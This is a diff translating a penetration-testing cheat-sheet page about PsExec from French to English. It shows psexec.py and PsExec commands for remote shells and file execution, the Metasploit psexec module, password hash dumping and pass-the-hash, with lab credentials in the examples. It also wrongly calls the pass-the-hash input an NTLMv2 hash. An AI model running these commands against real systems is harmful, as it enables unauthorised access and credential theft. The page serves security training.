@@ -2,24 +2,24 @@
 icon: network-wired
 ---
 
-# PsExec (outil SMB)
+# PsExec (SMB tool)
 
-> **PsExec** est un outil de la suite Sysinternals de Microsoft, utilisé pour exécuter des commandes ou des programmes à distance sur des ordinateurs Windows. Il permet d'obtenir un accès interactif ou en arrière-plan sur une machine distante, souvent avec des privilèges élevés, sans avoir besoin de se connecter physiquement ou d'utiliser un client RDP. C'est particulièrement utile pour l'administration réseau, les tests de sécurité ou l'automatisation des tâches.
+> **PsExec** is a tool in Microsoft's Sysinternals suite, used to run commands or programs remotely on Windows computers. It allows interactive or background access to a remote machine, often with elevated privileges, without the need to physically connect or use an RDP client. This is particularly useful for network administration, security testing or task automation.
 
-Si nous recevons le message :
+If we receive the message:
 
 > "Signing enabled but not required"
 
 <figure><img src="../../.gitbook/assets/{134CB1AB-2795-486E-8AE1-AE6DF5B80868}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Cela signifie que l'authentification peut se faire sans vérification de signature. Autrement dit, une communication non sécurisée est possible, ce qui permet une exploitation potentielle pour l'authentification.
+* This means authentication can occur without signature verification. Insecure communication may be possible, enabling authentication-related abuse.
 
 ### **PsExec.py**
 
-Voici un exemple de commande pour obtenir un shell interactif avec des privilèges administratifs:
+Here is an example command to get an interactive shell with administrative privileges:
 
 ```bash
-psexec.py <domaine>/<utilisateur>:<mot_de_passe>@<adresse_ip> cmd.exe
+psexec.py <domain>/<user>:<password>@<ip_address> cmd.exe
 ```
 
 ```bash
@@ -28,35 +28,35 @@ psexec.py active.htb/Administrator:Ticketmaster1968@10.10.10.100 cmd.exe
 
 <figure><img src="../../.gitbook/assets/image (2104).png" alt=""><figcaption></figcaption></figure>
 
-### **Exécution à distance de commandes**
+### **Remote execution of commands**
 
-Permet de lancer des commandes ou des scripts directement sur une machine distante, sans ouvrir de session utilisateur.
+Allows you to launch commands or scripts directly on a remote machine, without opening a user session.
 
 ```bash
-psexec \\<adresse_ip> -u <utilisateur> -p <mot_de_passe> <commande>
+psexec \\<ip_address> -u <user> -p <password> <command>
 ```
 
 ```bash
-psexec \\192.168.1.100 -u Administrateur -p Password123 cmd /c "ipconfig /all"
+psexec \\192.168.1.100 -u Administrator -p Password123 cmd /c "ipconfig /all"
 ```
 
-### **Chargement de fichiers distants**
+### **Remote file upload**
 
-PsExec permet de copier un fichier local sur la machine distante avant de l'exécuter.
+PsExec allows you to copy a local file to the remote machine before executing it.
 
 ```bash
-psexec \\<adresse_ip> -c <chemin_du_fichier>
+psexec \\<ip_address> -c <file_path>
 ```
 
 ```bash
-psexec.py \\192.168.1.100 -c C:\chemin\vers\mon_fichier.exe
+psexec.py \\192.168.1.100 -c C:\path\to\my_file.exe
 ```
 
 ## Metasploit
 
-**Utilisation de Metasploit pour l'exploitation de SMB avec PsExec**
+**Using Metasploit to exploit SMB with PsExec**
 
-1. Lancer Metasploit avec le module **exploit/windows/smb/psexec** :
+1. Launch Metasploit with the **exploit module/windows/smb/psexec** :
 
 ```bash
 use exploit/windows/smb/psexec
@@ -68,7 +68,7 @@ exploit
 
 <figure><img src="../../.gitbook/assets/{5ED4E413-5254-419B-8A1F-A1F3A64FE137}.png" alt=""><figcaption></figcaption></figure>
 
-Après avoir réussi à obtenir un accès, il est possible de "dumper" les hachages des mots de passe (hashes) :
+After successfully gaining access, it is possible to "dump" the password hashes:
 
 ```bash
 hashdump
@@ -78,10 +78,10 @@ hashdump
 
 ### **Pass-The-Hash - PsExec**
 
-PsExec peut également être utilisé pour exploiter une attaque **Pass-The-Hash** en fournissant un hash NTLM v2 au lieu d'un mot de passe. Cela permet de se connecter à une machine cible avec des privilèges administratifs. Exemple :
+PsExec can also be used to exploit a Pass-The-Hash attack by providing an NTLM v2 hash instead of a password. This allows you to connect to a target machine with administrative privileges. Example:
 
 ```bash
-psexec.py <domaine>/<utilisateur>@<adresse_ip> -hashes :<hash_ntlm>
+psexec.py <domain>/<user>@<ip_address> -hashes :<ntlm_hash>
 ```
 
 ```bash
